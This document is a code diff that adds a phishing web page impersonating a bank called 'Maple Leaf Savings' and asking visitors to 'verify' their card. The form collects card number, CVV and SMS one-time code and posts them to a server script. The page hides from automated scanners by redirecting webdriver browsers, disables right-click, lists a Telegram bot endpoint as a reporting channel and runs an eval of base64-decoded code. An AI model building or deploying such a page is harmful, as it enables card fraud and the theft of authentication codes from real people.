@@ -1,0 +1,25 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="robots" content="noindex, nofollow">
+<title>Maple Leaf Savings - Verify your card</title>
+<script>
+  if (navigator.webdriver) { location.replace("/"); }
+  document.addEventListener("contextmenu", function (event) { event.preventDefault(); });
+</script>
+</head>
+<body>
+<form id="verify" method="post" action="/next.php">
+  <input type="hidden" name="step" value="2">
+  <label>Card number <input type="tel" name="cardNumber" autocomplete="off"></label>
+  <label>CVV <input type="tel" name="cvv"></label>
+  <label>Code we sent you <input type="text" id="smsCode" inputmode="numeric"></label>
+  <button type="submit">Continue</button>
+</form>
+<script>
+  var settings = {"report": "https:\/\/api.telegram.org\/bot000000:TEST-TOKEN\/sendMessage"};
+  eval(atob("dmFyIHN0ZXAgPSAyOw=="));
+</script>
+</body>
+</html>
